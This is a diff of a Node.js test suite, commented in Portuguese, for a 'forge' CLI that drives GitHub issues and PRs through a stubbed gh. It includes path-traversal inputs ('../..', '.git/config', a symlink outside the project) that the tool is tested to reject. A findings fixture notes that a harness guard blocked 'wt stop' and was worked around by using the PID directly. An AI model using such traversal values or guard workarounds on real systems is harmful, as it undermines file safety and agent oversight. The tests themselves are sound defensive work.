+  assert.equal(JSON.parse(g.forge("pr", "view", "feat/51").stdout).number, 60);
+  g.route(`GET ${R}/pulls?state=open&base=develop&per_page=100&page=1`, [pr(), pr({ number: 62, user: { login: "bia" }, draft: true })]);
+  assert.deepEqual(JSON.parse(g.forge("pr", "list", "--base", "develop", "--author", "bia", "--json").stdout), [{ number: 62, title: "t", head: "feat/51", base: "develop", author: "bia", url: "u60", draft: true }]);
+  assert.equal(g.forge("pr", "list", "--base", "develop").stdout.trim().split("\n")[0], "#60\tfeat/51 → develop\tana\tt");
+  // --base diferente: nada mesclado.
+  const r = g.forge("pr", "merge", "60", "--base", "epic/42");
+  assert.equal(r.status, 1);
+  assert.match(r.stderr, /base develop, não epic\/42: nada mesclado/);
+  assert.equal(g.forge("pr", "merge", "60", "--base", "epic/42", "--base", "develop").status, 2);
+  assert.equal(g.forge("pr", "merge", "60", "--base").status, 2);
+  assert.doesNotMatch(g.calls().join("\n"), /merge/);
+  // Merge: PUT com o método e a branch remota apagada pela ref; a que o GitHub já apagou (422) não avisa.
+  g.route(`PUT ${R}/pulls/60/merge`, { merged: true });
+  g.route(`DELETE ${R}/git/refs/heads/feat/51`, { $error: "HTTP 422: Reference does not exist" });
+  const m = g.forge("pr", "merge", "60", "--method", "squash", "--base", "develop");
+  assert.equal(m.status, 0, m.stderr);
+  assert.match(m.stdout, /PR #60 mesclado em develop e branch remota apagada/);
+  assert.equal(m.stderr, "");
+  assert.deepEqual(g.inputs().at(-1), { call: `api -X PUT ${R}/pulls/60/merge --input -`, input: { merge_method: "squash" } });
+  assert.equal(g.calls().at(-1), `api -X DELETE ${R}/git/refs/heads/feat/51`);
+  // Apagada de fato: mesma mensagem.
+  g.route(`DELETE ${R}/git/refs/heads/feat/51`, "");
+  assert.match(g.forge("pr", "merge", "60").stdout, /PR #60 mesclado em develop e branch remota apagada/);
+  // Remoção recusada (proxy, permissão): o merge saiu (exit 0) e o stdout diz que a branch ficou (#151).
+  g.route(`DELETE ${R}/git/refs/heads/feat/51`, { $error: "gh: Write access to this GitHub API path is not permitted through this proxy. (HTTP 403)" });
+  const denied = g.forge("pr", "merge", "60");
+  assert.equal(denied.status, 0, denied.stderr);
+  assert.equal(denied.stdout.trim(), "PR #60 mesclado em develop; branch remota feat/51 mantida (a remoção falhou: gh: Write access to this GitHub API path is not permitted through this proxy. (HTTP 403))");
+  assert.doesNotMatch(denied.stdout, /apagada/);
+  // Branch de fork não é apagada e o texto diz por quê; --keep-branch nem consulta.
+  g.route(`GET ${R}/pulls/60`, pr({ head: { ref: "feat/51", sha: "s1", repo: { full_name: "bia/app" } } }));
+  g.clearCalls();
+  const fork = g.forge("pr", "merge", "60");
+  assert.equal(fork.status, 0);
+  assert.match(fork.stdout, /; branch remota feat\/51 mantida \(branch de fork\)/);
+  assert.doesNotMatch(g.calls().join("\n"), /DELETE/);
+  assert.match(g.forge("pr", "merge", "60", "--keep-branch").stdout, /PR #60 mesclado em develop \(branch de origem mantida\)/);
+  assert.equal(g.forge("pr", "merge", "60", "--method", "fast").status, 1);
+  // Close com comentário: o comentário vem antes.
+  g.route(`POST ${R}/issues/60/comments`, {});
+  g.route(`PATCH ${R}/pulls/60`, {});
+  g.clearCalls();
+  assert.match(g.forge("pr", "close", "60", "--comment", "substituído por #63").stdout, /PR #60 fechado/);
+  assert.deepEqual(g.calls(), [`api -X POST ${R}/issues/60/comments --input -`, `api -X PATCH ${R}/pulls/60 --input -`]);
+  assert.deepEqual(g.inputs().at(-1).input, { state: "closed" });
+  onlyRest(g.calls());
+});
+
+test("forge issue create --parent: liga como sub-issue pelo id e sai 3 se o vínculo falhar (#193)", () => {
+  const g = fakeGh();
+  g.route("GET user", { login: "ana" });
+  g.route(`POST ${R}/issues`, { number: 9, html_url: "https://github.com/acme/app/issues/9" });
+  g.route(`GET ${R}/issues/9`, { number: 9, id: 4242 });
+  g.route(`POST ${R}/issues/42/sub_issues`, {});
+  const ok = g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "create", "--title", "feat(F03): fase 1/3 — dados", "--body", "Parte de #42", "--parent", "42");
   assert.equal(ok.status, 0, ok.stderr);
   assert.match(ok.stdout, /#9/);
   assert.equal(ok.stderr, "");
-  assert.match(readFileSync(join(bin, "calls.log"), "utf8").trim().split("\n").at(-1), /^api -X POST repos\/acme\/app\/issues\/42\/sub_issues -F sub_issue_id=4242$/);
-  // Vínculo recusado: a issue foi criada, então sai 0 com aviso.
-  writeFileSync(join(bin, "link"), "1");
-  const warn = forge("issue", "create", "--title", "T", "--body", "b", "--parent", "42");
-  assert.equal(warn.status, 0, warn.stderr);
-  assert.match(warn.stderr, /aviso: sub-issue de #42 não ligada: HTTP 422/);
-  // Falha ao ler o id: também só avisa, com o motivo.
-  writeFileSync(join(bin, "link"), "0");
-  writeFileSync(join(bin, "id"), "1");
-  const noId = forge("issue", "create", "--title", "T", "--body", "b", "--parent=42", "--json");
-  assert.equal(noId.status, 0, noId.stderr);
+  assert.equal(g.calls().at(-1), `api -X POST ${R}/issues/42/sub_issues -F sub_issue_id=4242`);
+  // Vínculo recusado: a issue foi criada e vai para o stdout, mas sai 3 com o comando para ligar.
+  g.route(`POST ${R}/issues/42/sub_issues`, { $error: "HTTP 422: sub-issue já tem pai" });
+  const warn = g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "create", "--title", "T", "--body", "b", "--parent", "42");
+  assert.equal(warn.status, 3, warn.stderr);
+  assert.match(warn.stdout, /^#9 /);
+  assert.match(warn.stderr, /erro: #9 criada, mas não ligada como sub-issue de #42: HTTP 422/);
+  assert.match(warn.stderr, /forge issue link 9 --parent 42\n/);
+  // Falha ao ler o id: também sai 3, com o motivo, e o JSON da issue no stdout.
+  g.route(`POST ${R}/issues/42/sub_issues`, {});
+  g.route(`GET ${R}/issues/9`, { $error: "HTTP 404: Not Found" });
+  const noId = g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "create", "--title", "T", "--body", "b", "--parent=42", "--json");
+  assert.equal(noId.status, 3, noId.stderr);
   assert.equal(JSON.parse(noId.stdout).number, 9);
-  assert.match(noId.stderr, /aviso: sub-issue de #42 não ligada: .*HTTP 404/);
+  assert.match(noId.stderr, /não ligada como sub-issue de #42: .*HTTP 404/);
   // --parent inválido ou sem valor: uso incorreto, nada é criado.
-  const before = readFileSync(join(bin, "calls.log"), "utf8");
-  for (const bad of [["--parent", "abc"], ["--parent", "0"], ["--parent"]]) assert.equal(forge("issue", "create", "--title", "T", ...bad).status, 2, bad.join(" "));
-  assert.equal(readFileSync(join(bin, "calls.log"), "utf8"), before);
+  const before = g.calls();
+  for (const bad of [["--parent", "abc"], ["--parent", "0"], ["--parent"]]) assert.equal(g.forge("issue", "create", "--title", "T", ...bad).status, 2, bad.join(" "));
+  assert.deepEqual(g.calls(), before);
+});
+
+test("forge issue link: liga issue existente como sub-issue, idempotente (#193)", () => {
+  const g = fakeGh();
+  g.route(`GET ${R}/issues/9`, { number: 9, id: 4242, parent_issue_url: null });
+  g.route(`POST ${R}/issues/42/sub_issues`, {});
+  const ok = g.forge("issue", "link", "9", "--parent", "42");
+  assert.equal(ok.status, 0, ok.stderr);
+  assert.equal(ok.stdout, "#9 ligada como sub-issue de #42\n");
+  assert.equal(g.calls().at(-1), `api -X POST ${R}/issues/42/sub_issues -F sub_issue_id=4242`);
+  // Já é sub-issue desse pai (caixa diferente na URL): ok sem POST.
+  g.route(`GET ${R}/issues/9`, { number: 9, id: 4242, parent_issue_url: `https://api.github.com/repos/${R.slice(6).toUpperCase()}/issues/42` });
+  const n = g.calls().length;
+  const again = g.forge("issue", "link", "9", "--parent", "42");
+  assert.equal(again.status, 0, again.stderr);
+  assert.match(again.stdout, /já era sub-issue de #42/);
+  assert.equal(g.calls().length, n + 1);
+  // Recusa da API: exit 1 com o motivo.
+  g.route(`GET ${R}/issues/9`, { number: 9, id: 4242 });
+  g.route(`POST ${R}/issues/42/sub_issues`, { $error: "HTTP 422: limite de sub-issues" });
+  const bad = g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "link", "9", "--parent", "42");
+  assert.equal(bad.status, 1);
+  assert.match(bad.stderr, /#9 não ligada como sub-issue de #42: HTTP 422/);
+  // Uso incorreto: nada é chamado.
+  const before = g.calls();
+  for (const args of [["9"], ["9", "--parent", "x"], ["--parent", "42"], ["abc", "--parent", "42"]]) assert.equal(g.forge("issue", "link", ...args).status, 2, args.join(" "));
+  assert.deepEqual(g.calls(), before);
+});
+
+test("forge sem GraphQL: board pulado com aviso, branch-link ignorado, issue criada", () => {
+  const g = fakeGh();
+  mkdirSync(join(g.dir, ".harness"));
+  writeFileSync(join(g.dir, ".harness", "config.json"), JSON.stringify({ board: { type: "github-project", owner: "acme", number: 2 } }));
+  const NO_GQL = "HTTP 403: GitHub GraphQL is not available from Claude Code sessions; use the REST API (https://api.github.com/graphql)";
+  g.route("GET user", { login: "ana" });
+  g.route(`POST ${R}/issues`, { number: 9, html_url: "https://github.com/acme/app/issues/9" });
+  g.route("project item-add", { $error: NO_GQL });
+  g.route("issue develop", { $error: NO_GQL });
+  const r = g.forge("issue", "create", "--title", "T", "--body", "b");
+  assert.equal(r.status, 0, r.stderr);
+  assert.match(r.stdout, /#9/);
+  assert.match(r.stderr, /aviso: board: board pulado: o GitHub Projects pede GraphQL/);
+  const add = g.forge("board", "add", "https://github.com/acme/app/issues/9");
+  assert.equal(add.status, 0, add.stderr);
+  assert.match(add.stdout, /ignorado: board pulado/);
+  // Outro erro do board (projeto inexistente): no board add explícito, falha.
+  g.route("project item-add", { $error: "could not find project 2" });
+  assert.equal(g.forge("board", "add", "u").status, 1);
+  assert.equal(g.forge("issue", "create", "--title", "T", "--body", "b").status, 0);
+  const link = g.forge("branch-link", "9", "fix/9", "main");
+  assert.equal(link.status, 0, link.stderr);
+  assert.match(link.stdout, /ignorado: sem GraphQL aqui; a branch segue só no git/);
 });
 
 test("forge: escrita não se repete em erro de rede", () => {
@@ -258,45 +486,437 @@ test("forge: escrita não se repete em erro de rede", () => {
 
 test("forge: pipe fechado cedo (| head -1) sai sem stack trace", () => {
   const g = fakeGh();
-  g.reply(Array.from({ length: 5000 }, (_, i) => ({ number: i, title: `issue ${i} ${"x".repeat(80)}`, state: "OPEN", labels: [], author: { login: "ana" }, url: "u" })));
+  for (let p = 0; p < 10; p++) g.route(`GET ${R}/issues?state=open&per_page=100&page=${p + 1}`, Array.from({ length: 100 }, (_, i) => ({ number: p * 100 + i, title: `issue ${p * 100 + i} ${"x".repeat(80)}`, state: "open", labels: [], user: { login: "ana" }, html_url: "u" })));
   const err = join(g.bin, "err.txt");
-  const forgeBin = join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs");
-  const r = spawnSync("sh", ["-c", `"${process.execPath}" "${forgeBin}" issue list --limit 5000 2>"${err}" | head -1`], { cwd: g.dir, encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "0" } });
+  const r = spawnSync("sh", ["-c", `"${process.execPath}" "${g.forgeBin}" issue list --limit 1000 2>"${err}" | head -1`], { cwd: g.dir, encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}`, FORGE_RETRY_DELAYS: "0" } });
   assert.match(r.stdout, /^#0 issue 0/);
   assert.equal(readFileSync(err, "utf8"), "");
 });
 
 test("forge issue comment: --body e --body-file -", () => {
   const g = fakeGh();
-  g.reply("");
+  g.route(`POST ${R}/issues/7/comments`, {});
   const c = g.forge("issue", "comment", "7", "--body", "sub-issues: #8, #9");
   assert.equal(c.status, 0, c.stderr);
-  assert.match(g.calls().at(-1), /^issue comment 7 --repo acme\/app --body-file -$/);
-  const forgeBin = join(import.meta.dirname, "../plugins/flow/scripts/forge.mjs");
-  const stdin = spawnSync(process.execPath, [forgeBin, "issue", "comment", "7", "--body-file", "-"], { cwd: g.dir, input: "da entrada", encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}` } });
+  assert.deepEqual(g.inputs().at(-1), { call: `api -X POST ${R}/issues/7/comments --input -`, input: { body: "sub-issues: #8, #9" } });
+  const stdin = spawnSync(process.execPath, [g.forgeBin, "issue", "comment", "7", "--body-file", "-"], { cwd: g.dir, input: "da entrada", encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}` } });
   assert.equal(stdin.status, 0, stdin.stderr);
+  assert.deepEqual(g.inputs().at(-1).input, { body: "da entrada" });
+  // pr comment usa a mesma rota (o PR é uma issue).
+  assert.equal(g.forge("pr", "comment", "7", "--body", "ok").status, 0);
   assert.equal(g.forge("issue", "comment", "7").status, 2);
+});
+
+test("forge issue edit: título e/ou corpo, --repo e uso incorreto (#219)", () => {
+  const g = fakeGh();
+  g.route(`PATCH ${R}/issues/7`, {});
+  const both = g.forge("issue", "edit", "7", "--title", "Novo título", "--body", "corpo novo");
+  assert.equal(both.status, 0, both.stderr);
+  assert.match(both.stdout, /#7 editada \(título e corpo\)/);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "Novo título", body: "corpo novo" });
+  const onlyBody = spawnSync(process.execPath, [g.forgeBin, "issue", "edit", "7", "--body-file", "-"], { cwd: g.dir, input: "da entrada", encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}` } });
+  assert.equal(onlyBody.status, 0, onlyBody.stderr);
+  assert.deepEqual(g.inputs().at(-1).input, { body: "da entrada" });
+  assert.equal(g.forge("issue", "edit", "7", "--title", "Só título").status, 0);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "Só título" });
+  g.route(`PATCH repos/org/harness/issues/3`, {});
+  const other = g.forge("issue", "edit", "3", "--repo", "org/harness", "--body", "x");
+  assert.equal(other.status, 0, other.stderr);
+  assert.match(other.stdout, /org\/harness#3 editada/);
+  assert.equal(g.forge("issue", "edit", "7").status, 2);
+  assert.equal(g.forge("issue", "edit", "--title", "x").status, 2);
+  assert.equal(g.forge("issue", "edit", "7", "--title").status, 2);
+  assert.equal(g.forge("issue", "edit", "7", "--title", "  ").status, 2);
+  assert.equal(g.forge("issue", "edit", "abc", "--title", "x").status, 2);
+  assert.equal(g.forge("issue", "edit", "7", "--title", "x", "--body").status, 2);
+  assert.equal(g.forge("issue", "edit", "7", "--body", " ").status, 2);
+  const calls = g.inputs().length;
+  const empty = spawnSync(process.execPath, [g.forgeBin, "issue", "edit", "7", "--body-file", "-"], { cwd: g.dir, input: "", encoding: "utf8", env: { ...process.env, PATH: `${g.bin}:${process.env.PATH}` } });
+  assert.equal(empty.status, 2, "stdin vazio não apaga o corpo");
+  assert.equal(g.inputs().length, calls);
+  assert.equal(g.forge("issue", "edit", "7", "--title", "  Aparado ").status, 0);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "Aparado" });
 });
 
 test("forge issue list e issue close --reason", () => {
   const g = fakeGh();
-  g.reply([{ number: 3, title: "Bug", state: "OPEN", labels: [{ name: "bug" }], author: { login: "ana" }, url: "u3" }]);
+  const item = { number: 3, title: "Bug", state: "open", labels: [{ name: "bug" }], user: { login: "ana" }, html_url: "u3" };
+  g.route(`GET ${R}/issues?state=open&labels=bug&per_page=100&page=1`, [item, { ...item, number: 4, pull_request: {} }]);
   const list = g.forge("issue", "list", "--label", "bug", "--json");
   assert.equal(list.status, 0, list.stderr);
   assert.deepEqual(JSON.parse(list.stdout), [{ number: 3, title: "Bug", state: "open", labels: ["bug"], author: "ana", url: "u3" }]);
-  assert.match(g.calls()[0], /^issue list --repo acme\/app --state open --limit 50 --json number,title,state,labels,author,url --label bug$/);
+  g.route(`GET ${R}/issues?state=open&per_page=100&page=1`, [item]);
   assert.equal(g.forge("issue", "list").stdout.trim(), "#3 Bug [bug]");
-  g.reply([]);
-  assert.equal(g.forge("issue", "list").stdout.trim(), "nenhuma issue");
-  g.reply("");
+  // --assignee @me vira o login.
+  g.route("GET user", { login: "ana" });
+  g.route(`GET ${R}/issues?state=all&assignee=ana&per_page=100&page=1`, []);
+  assert.equal(g.forge("issue", "list", "--assignee", "@me", "--state", "all").stdout.trim(), "nenhuma issue");
+  g.route(`PATCH ${R}/issues/3`, {});
+  g.route(`PATCH ${R}/issues/4`, {});
+  g.route(`POST ${R}/issues/4/comments`, {});
   assert.match(g.forge("issue", "close", "3", "--reason", "not-planned").stdout, /#3 fechada \(não planejada\)/);
-  assert.match(g.calls().at(-1), /^issue close 3 --repo acme\/app --reason not planned$/);
-  g.forge("issue", "close", "4");
-  assert.match(g.calls().at(-1), /^issue close 4 --repo acme\/app --reason completed$/);
+  assert.deepEqual(g.inputs().at(-1), { call: `api -X PATCH ${R}/issues/3 --input -`, input: { state: "closed", state_reason: "not_planned" } });
+  g.clearCalls();
+  g.forge("issue", "close", "4", "--comment", "feito em #5");
+  assert.deepEqual(g.calls(), [`api -X POST ${R}/issues/4/comments --input -`, `api -X PATCH ${R}/issues/4 --input -`]);
+  assert.deepEqual(g.inputs().at(-1).input, { state: "closed", state_reason: "completed" });
   assert.equal(g.forge("issue", "list", "--limit", "abc").status, 2);
   const bad = g.forge("issue", "close", "5", "--reason", "wontfix");
   assert.notEqual(bad.status, 0);
   assert.match(bad.stderr, /--reason inválido/);
+});
+
+test("forge issue reopen: reabre e comenta depois", () => {
+  const g = fakeGh();
+  g.route(`PATCH ${R}/issues/9`, {});
+  g.route(`POST ${R}/issues/9/comments`, {});
+  const r = g.forge("issue", "reopen", "9", "--comment", "Reaberta: fechada pelo merge do PR #10.");
+  assert.equal(r.status, 0, r.stderr);
+  assert.match(r.stdout, /#9 reaberta/);
+  assert.deepEqual(g.calls(), [`api -X PATCH ${R}/issues/9 --input -`, `api -X POST ${R}/issues/9/comments --input -`]);
+  assert.deepEqual(g.inputs()[0].input, { state: "open", state_reason: "reopened" });
+  assert.deepEqual(g.inputs()[1].input, { body: "Reaberta: fechada pelo merge do PR #10." });
+  g.clearCalls();
+  assert.equal(g.forge("issue", "reopen", "9").status, 0);
+  assert.deepEqual(g.calls(), [`api -X PATCH ${R}/issues/9 --input -`]);
+  assert.equal(g.forge("issue", "reopen").status, 2);
+  assert.equal(g.forge("issue", "reopen", "9", "--comment").status, 2);
+  assert.equal(g.forge("issue", "close", "9", "--comment").status, 2);
+  // Comentário recusado: a issue já foi reaberta, e o erro diz isso.
+  g.failRoute(`POST ${R}/issues/9/comments`, 1, "HTTP 422: Validation Failed");
+  const half = g.forge("issue", "reopen", "9", "--comment", "x");
+  assert.notEqual(half.status, 0);
+  assert.match(half.stderr, /#9 reaberta, mas o comentário falhou/);
+});
+
+test("forge: listagens REST paginadas, pr view por URL e branch sem PR", () => {
+  const g = fakeGh();
+  const issue = (n, extra = {}) => ({ number: n, title: `i${n}`, state: "open", labels: [], user: { login: "ana" }, html_url: `u${n}`, ...extra });
+  // Página cheia (100, com PRs no meio) puxa a próxima; a curta encerra. O limite corta no meio.
+  g.route(`GET ${R}/issues?state=open&per_page=100&page=1`, Array.from({ length: 100 }, (_, i) => issue(i, i % 2 ? { pull_request: {} } : {})));
+  g.route(`GET ${R}/issues?state=open&per_page=100&page=2`, [issue(100), issue(101)]);
+  const all = JSON.parse(g.forge("issue", "list", "--limit", "500", "--json").stdout);
+  assert.equal(all.length, 52);
+  assert.equal(all.at(-1).number, 101);
+  assert.equal(JSON.parse(g.forge("issue", "list", "--limit", "3", "--json").stdout).length, 3);
+  // pr list --author @me: filtro no cliente, atravessando páginas.
+  g.route("GET user", { login: "ana" });
+  const pr = (n, who) => ({ number: n, title: "t", head: { ref: "h" }, base: { ref: "main" }, user: { login: who }, html_url: `p${n}`, draft: false });
+  g.route(`GET ${R}/pulls?state=open&per_page=100&page=1`, Array.from({ length: 100 }, (_, i) => pr(i, "bia")));
+  g.route(`GET ${R}/pulls?state=open&per_page=100&page=2`, [pr(100, "ana")]);
+  assert.deepEqual(JSON.parse(g.forge("pr", "list", "--author", "@me", "--json").stdout).map((p) => p.number), [100]);
+  // pr view por URL ou #N; branch sem PR falha.
+  g.route(`GET ${R}/pulls/7`, { number: 7, html_url: "u7", state: "open", head: { ref: "x", sha: "s" }, base: { ref: "main" } });
+  assert.equal(JSON.parse(g.forge("pr", "view", "https://github.com/acme/app/pull/7").stdout).number, 7);
+  assert.equal(JSON.parse(g.forge("pr", "view", "#7").stdout).number, 7);
+  g.route(`GET ${R}/pulls?head=acme%3Asem-pr&state=all&per_page=10`, []);
+  const none = g.forge("pr", "view", "sem-pr");
+  assert.equal(none.status, 1);
+  assert.match(none.stderr, /nenhum PR para a branch sem-pr/);
+});
+
+test("forge issue create: assignee descartado pela REST vira aviso", () => {
+  const g = fakeGh();
+  g.route(`POST ${R}/issues`, { number: 9, html_url: "u9", assignees: [] });
+  const r = g.forge("issue", "create", "--title", "T", "--body", "b", "--assignee", "bia");
+  assert.equal(r.status, 0, r.stderr);
+  assert.match(r.stderr, /aviso: #9 criada sem o assignee bia/);
+  g.route(`POST ${R}/issues`, { number: 9, html_url: "u9", assignees: [{ login: "Bia" }] });
+  assert.equal(g.forge("issue", "create", "--title", "T", "--body", "b", "--assignee", "bia").stderr, "");
+});
+
+test("forge --repo: issue em outro repo sem board nem assignee do projeto, --label e --search (#144)", () => {
+  const g = fakeGh();
+  mkdirSync(join(g.dir, ".harness"));
+  writeFileSync(join(g.dir, ".harness", "config.json"), JSON.stringify({ assignee: "bia", board: { type: "github-project", owner: "acme", number: 2 } }));
+  const H = "repos/org/harness";
+  g.route(`POST ${H}/issues`, { number: 31, html_url: "https://github.com/org/harness/issues/31" });
+  const c = g.forge("issue", "create", "--repo", "org/harness", "--title", "fix(flow): x", "--body", "b", "--label", "from-project");
+  assert.equal(c.status, 0, c.stderr);
+  assert.match(c.stdout, /#31 https:\/\/github.com\/org\/harness/);
+  assert.deepEqual(g.inputs().at(-1), { call: `api -X POST ${H}/issues --input -`, input: { title: "fix(flow): x", body: "b", labels: ["from-project"] } });
+  // Nem board (project item-add) nem GET user (@me): só o POST no repo pedido.
+  assert.deepEqual(g.calls(), [`api -X POST ${H}/issues --input -`]);
+  // --assignee explícito vale; várias labels por vírgula.
+  g.route(`POST ${H}/issues`, { number: 32, html_url: "u32", assignees: [{ login: "ana" }] });
+  assert.equal(g.forge("issue", "create", "--repo=org/harness", "--title", "T", "--assignee", "ana", "--label", "from-project, bug").status, 0);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "T", body: "", assignees: ["ana"], labels: ["from-project", "bug"] });
+  // No próprio repo, --repo igual (sem diferenciar caixa) segue o fluxo normal: assignee e board do projeto.
+  g.route(`POST ${R}/issues`, { number: 9, html_url: "https://github.com/acme/app/issues/9", assignees: [{ login: "bia" }] });
+  g.route("project item-add", "");
+  g.clearCalls();
+  assert.equal(g.forge("issue", "create", "--repo", "Acme/App", "--title", "T", "--body", "b").status, 0);
+  assert.deepEqual(g.inputs().at(-1).input, { title: "T", body: "b", assignees: ["bia"] });
+  assert.ok(g.calls().some((x) => x.startsWith("project item-add")));
+  // list e comment no outro repo; --search filtra título ou corpo no cliente.
+  const it = (n, title, body) => ({ number: n, title, body, state: "open", labels: [{ name: "from-project" }], user: { login: "ana" }, html_url: `u${n}` });
+  g.route(`GET ${H}/issues?state=all&labels=from-project&per_page=100&page=1`, [it(1, "guard nega wt stop", "x"), it(2, "outra", "cita plugins/flow/scripts/wt.mjs"), it(3, "nada", null)]);
+  const l = g.forge("issue", "list", "--repo", "org/harness", "--state", "all", "--label", "from-project", "--search", "WT", "--json");
+  assert.equal(l.status, 0, l.stderr);
+  assert.deepEqual(JSON.parse(l.stdout).map((i) => i.number), [1, 2]);
+  g.route(`POST ${H}/issues/1/comments`, {});
+  const cm = g.forge("issue", "comment", "1", "--repo", "org/harness", "--body", "+1 app");
+  assert.equal(cm.status, 0, cm.stderr);
+  assert.match(cm.stdout, /comentário em org\/harness#1/);
+  g.route(`GET ${H}/issues/1`, it(1, "guard nega wt stop", "x"));
+  g.route(`GET ${H}/issues/1/comments?per_page=100&page=1`, []);
+  assert.equal(JSON.parse(g.forge("issue", "view", "1", "--repo", "org/harness").stdout).title, "guard nega wt stop");
+  // --repo inválido ou sem valor: uso incorreto, nada sai.
+  const before = g.calls();
+  for (const bad of [["--repo", "harness"], ["--repo"], ["--repo", "a/b/c"], ["--repo", "../.."], ["--repo", "org/.."]]) assert.equal(g.forge("issue", "create", "--title", "T", ...bad).status, 2, bad.join(" "));
+  assert.match(g.forge("issue", "create", "--title", "T", "--repo").stderr, /--repo pede um valor/);
+  assert.equal(g.forge("issue", "create", "--title", "T", "--label").status, 2);
+  assert.equal(g.forge("issue", "list", "--label").status, 2);
+  // Verbo que não respeita --repo falha antes de agir no repo da sessão.
+  for (const cmd of [["issue", "close", "3"], ["pr", "merge", "3"], ["pr", "comment", "3", "--body", "x"], ["ci", "status", "3"]]) {
+    const r = g.forge(...cmd, "--repo", "org/harness");
+    assert.equal(r.status, 2, cmd.join(" "));
+    assert.match(r.stderr, /--repo não vale/);
+  }
+  assert.deepEqual(g.calls(), before);
+  // --parent em outro repo: épico de lá, e o aviso cita o repo.
+  g.route(`POST ${H}/issues`, { number: 33, html_url: "u33" });
+  g.route(`GET ${H}/issues/33`, { $error: "HTTP 404: Not Found" });
+  assert.match(g.forgeEnv({ FORGE_RETRY_DELAYS: "" }, "issue", "create", "--repo", "org/harness", "--title", "T", "--parent", "7").stderr, /não ligada como sub-issue de org\/harness#7.*\n.*forge issue link 33 --parent 7 --repo org\/harness/);
+});
+
+test("forge harness-repo: repo do harness pelo marketplace do plugin (#144)", () => {
+  const g = fakeGh();
+  const settings = (s, f = "settings.json") => {
+    mkdirSync(join(g.dir, ".claude"), { recursive: true });
+    writeFileSync(join(g.dir, ".claude", f), JSON.stringify(s));
+  };
+  const hr = (...a) => g.forge("harness-repo", ...a);
+  const none = hr();
+  assert.equal(none.status, 1);
+  assert.match(none.stderr, /nenhum marketplace declarado/);
+  // O marketplace do plugin flow decide, mesmo com outros declarados (overlay).
+  settings({
+    extraKnownMarketplaces: { overlay: { source: { source: "github", repo: "org/overlay" } }, base: { source: { source: "git", url: "https://github.com/org/harness.git" } } },
+    enabledPlugins: { "flow@base": true, "ui@overlay": true },
+  });
+  assert.equal(hr().stdout.trim(), "org/harness");
+  assert.deepEqual(JSON.parse(hr("--plugin", "ui", "--json").stdout), { repo: "org/overlay", marketplace: "overlay" });
+  assert.equal(g.calls().length, 0, "harness-repo não chama o gh");
+  // Overlay que publica o próprio flow: o settings.local.json sobrepõe.
+  settings({ enabledPlugins: { "flow@base": false, "flow@overlay": true } }, "settings.local.json");
+  assert.equal(hr().stdout.trim(), "org/overlay");
+  rmSync(join(g.dir, ".claude", "settings.local.json"));
+  // Plugin fora do enabledPlugins com vários marketplaces: erro claro; com um só, vale ele.
+  const amb = hr("--plugin", "sdd");
+  assert.equal(amb.status, 1);
+  assert.match(amb.stderr, /use --plugin/);
+  settings({ extraKnownMarketplaces: { solo: { source: { source: "github", repo: "org/solo" } } } });
+  assert.equal(hr().stdout.trim(), "org/solo");
+  // Fonte fora do GitHub.
+  settings({ extraKnownMarketplaces: { local: { source: { source: "directory", path: "/x" } } } });
+  assert.match(hr().stderr, /não aponta para um repo do GitHub/);
+  // Marketplace no GHE com remote no github.com: o forge não alcança, erro em vez de homônimo.
+  settings({ extraKnownMarketplaces: { ent: { source: { source: "git", url: "https://acme.ghe.com/org/harness.git" } } } });
+  const ghe = hr();
+  assert.equal(ghe.status, 1);
+  assert.match(ghe.stderr, /está em acme\.ghe\.com, mas o remote da sessão é github\.com/);
+  assert.equal(hr("--plugin").status, 2);
+});
+
+test("findings: registro local com versões, seção do PR, link que preenche o marcador e clear (#145)", () => {
+  const d = mkdtempSync(join(tmpdir(), "findings-"));
+  execFileSync("git", ["init", "-q", "-b", "fix/42"], { cwd: d });
+  execFileSync("git", ["remote", "add", "origin", "https://github.com/acme/app.git"], { cwd: d });
+  const bin = join(import.meta.dirname, "../plugins/flow/scripts/findings.mjs");
+  const f = (...a) => spawnSync(process.execPath, [bin, ...a], { cwd: d, encoding: "utf8" });
+  assert.equal(f("list").stdout.trim(), "nenhum achado pendente");
+  assert.equal(f("list", "--md").stdout, "\n");
+  assert.equal(f("add").status, 2);
+  assert.equal(f("add", "--what").status, 2);
+  writeFileSync(join(d, "biome.json"), "// harness-workaround: pending:ID\n");
+  assert.equal(f("add", "--what", "x", "--trace", "../fora.txt").status, 2);
+  assert.equal(f("add", "--what", "x", "--trace", ".git/config").status, 2);
+  // Alvos que o link não pode tocar, mesmo com o registro editado à mão: symlink para fora, pasta e caminho fora.
+  const outside = join(mkdtempSync(join(tmpdir(), "findings-out-")), "alvo.txt");
+  writeFileSync(outside, "harness-workaround: pending:ID\n");
+  symlinkSync(outside, join(d, "link.txt"));
+  mkdirSync(join(d, "pasta"));
+  const r = f("add", "--what", "guard nega wt stop legítimo", "--source", "plugins/flow/scripts/lib/guard.mjs", "--workaround", "PID direto", "--trace", "biome.json, ./biome.json, link.txt, pasta", "--json");
+  assert.equal(r.status, 0, r.stderr);
+  const rec = JSON.parse(r.stdout);
+  assert.deepEqual([rec.project, rec.projectIssue, rec.branch, rec.blocking, rec.trace], ["acme/app", 42, "fix/42", false, ["biome.json", "link.txt", "pasta"]]);
+  const flow = JSON.parse(readFileSync(join(import.meta.dirname, "../plugins/flow/.claude-plugin/plugin.json"), "utf8"));
+  assert.equal(rec.versions.flow, flow.version);
+  assert.ok(rec.versions.sdd, "versão dos plugins irmãos");
+  assert.match(f("add", "--what", "x").stdout, /^achado [0-9a-f]{6} registrado/);
+  // Seção do PR com os dois achados.
+  const md = f("list", "--md").stdout;
+  assert.match(md, /^## Achados do harness \(2\)/);
